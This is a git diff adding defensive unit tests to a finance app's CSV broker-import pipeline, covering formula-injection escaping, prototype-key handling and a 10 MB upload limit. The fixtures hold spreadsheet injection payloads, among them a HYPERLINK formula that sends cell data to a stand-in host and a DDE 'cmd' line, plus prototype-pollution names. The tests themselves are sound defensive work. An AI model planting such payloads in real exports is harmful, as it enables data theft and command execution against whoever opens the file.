@@ -300,6 +300,50 @@ describe('券商匯入管線與匯入精靈行為驗證 (importPipeline.spec.ts)
         expect(normalizeRocOrIsoDate('無效日期')).toBeNull();
       });
     });
+
+    describe('escapeCsvCell 公式注入精準防護', () => {
+      it('應於公式危險前綴（=、+、-、@ 及前導空白/Tab 接續公式）前置單引號並維持 RFC 4180 引號包裹', () => {
+        const escapeCsvCell = (
+          importerUtils as unknown as { escapeCsvCell?: (value: unknown) => string }
+        ).escapeCsvCell;
+        expect(typeof escapeCsvCell).toBe('function');
+
+        const dangerousValues = [
+          '=HYPERLINK("https://evil.example/?d="&A2)',
+          "+cmd|' /C calc'!A0",
+          '@SUM(A1:A2)',
+          '-1+2',
+          '\t=1+1',
+          '  =1+1',
+        ];
+
+        for (const raw of dangerousValues) {
+          const escaped = escapeCsvCell!(raw);
+          const parsedRows = parseCsvRows(escaped);
+          expect(parsedRows).toHaveLength(1);
+          expect(parsedRows[0][0]).toBe(`'${raw}`);
+        }
+
+        // 含逗號與引號之公式值除了前置單引號，仍必須以雙引號包裹並正確跳脫內部雙引號
+        const formulaWithCommaAndQuote = '=HYPERLINK("https://evil.example/?a=1,2")';
+        const escapedComplex = escapeCsvCell!(formulaWithCommaAndQuote);
+        expect(escapedComplex.startsWith('"\'=')).toBe(true);
+        expect(escapedComplex.endsWith('"')).toBe(true);
+        expect(parseCsvRows(escapedComplex)[0][0]).toBe(`'${formulaWithCommaAndQuote}`);
+      });
+
+      it('純負數數值與純數字字串不應加單引號，應維持原數值', () => {
+        const escapeCsvCell = (
+          importerUtils as unknown as { escapeCsvCell?: (value: unknown) => string }
+        ).escapeCsvCell;
+        expect(typeof escapeCsvCell).toBe('function');
+
+        expect(escapeCsvCell!(-2500)).toBe('-2500');
+        expect(escapeCsvCell!(-1250.5)).toBe('-1250.5');
+        expect(escapeCsvCell!('-123.45')).toBe('-123.45');
+        expect(escapeCsvCell!('+45.6')).toBe('+45.6');
+      });
+    });
   });
 
   // ============================================================================
@@ -455,6 +499,36 @@ describe('券商匯入管線與匯入精靈行為驗證 (importPipeline.spec.ts)
       invalidParsed.rows.forEach((row) => {
         expect(row.errors.length, `第 ${row.lineNumber} 列誤填 dailySyncType 應回報列級錯誤`).toBeGreaterThan(0);
       });
+    });
+
+    it('CSV 原型鏈屬性查找防護：表頭或列值為 constructor / toString / valueOf / __proto__ 時應穩定回報錯誤且不寫入原型方法', () => {
+      // 1. 表頭為原型屬性名稱時應回報表頭缺失錯誤
+      const badHeaderCsv = [
+        'constructor,toString,__proto__',
+        '2026-03-01,deposit,TWD',
+      ].join('\n');
+      const badHeaderParsed = sandDollarCsvPlugin.parse(badHeaderCsv);
+      expect(badHeaderParsed.errors.length).toBeGreaterThan(0);
+
+      // 2. 表頭合法，但 type / tradeKind / incomeCategory / dailySyncType 傳入原型屬性名稱
+      const prototypeNames = ['constructor', 'toString', 'valueOf', '__proto__'];
+      for (const protoName of prototypeNames) {
+        const csvLines = [
+          'date,type,tradeKind,incomeCategory,currency,amount,dailySyncType',
+          `2026-03-01,${protoName},,,,1000,`,
+          `2026-03-02,buy,${protoName},,,1000,`,
+          `2026-03-03,dividend,,${protoName},TWD,1000,`,
+          `2026-03-04,withdraw,,,,1000,${protoName}`,
+        ].join('\n');
+
+        const parsed = sandDollarCsvPlugin.parse(csvLines);
+        expect(parsed.errors).toEqual([]);
+        expect(parsed.rows).toHaveLength(4);
+        for (const row of parsed.rows) {
+          expect(row.errors.length).toBeGreaterThan(0);
+          expect(row.event).toBeUndefined();
+        }
+      }
     });
   });
 
@@ -1470,6 +1544,38 @@ describe('券商匯入管線與匯入精靈行為驗證 (importPipeline.spec.ts)
       expect(expenses[0].paymentMethod).toBe('測試電支');
       expect(expenses[0].merchant).toBe('早餐店');
       expect(invEvents[1].syncedDailyRecordId).toBeUndefined();
+    });
+
+    it('選擇超過 10 MB 之檔案時應顯示 10 MB 上限錯誤訊息且不呼叫 arrayBuffer() 或 text()', async () => {
+      const accountId = await addInvestmentAccount(
+        {
+          name: '大檔測試帳戶',
+          initialCapitalTwd: 100000,
+          initialCapitalDate: '2026-01-01',
+          createdAt: Date.now(),
+          updatedAt: Date.now(),
+        },
+        investmentDb,
+      );
+      const accounts = await investmentDb.accounts.toArray();
+
+      const { container, cleanup } = mountWizardModal({ accounts });
+      activeCleanups.push(cleanup);
+      await flushAsync();
+
+      const fileInput = await advanceWizardToUploadStep(container, accountId);
+
+      const oversizedFile = new File(['dummy'], 'oversized-import.csv', { type: 'text/csv' });
+      Object.defineProperty(oversizedFile, 'size', { value: 11 * 1024 * 1024 });
+      const arrayBufferSpy = vi.spyOn(oversizedFile, 'arrayBuffer');
+      const textSpy = vi.spyOn(oversizedFile, 'text');
+
+      dispatchFileUpload(fileInput, oversizedFile);
+      await flushAsync(100);
+
+      expect(container.textContent).toMatch(/10\s*MB/i);
+      expect(arrayBufferSpy).not.toHaveBeenCalled();
+      expect(textSpy).not.toHaveBeenCalled();
     });
   });
 
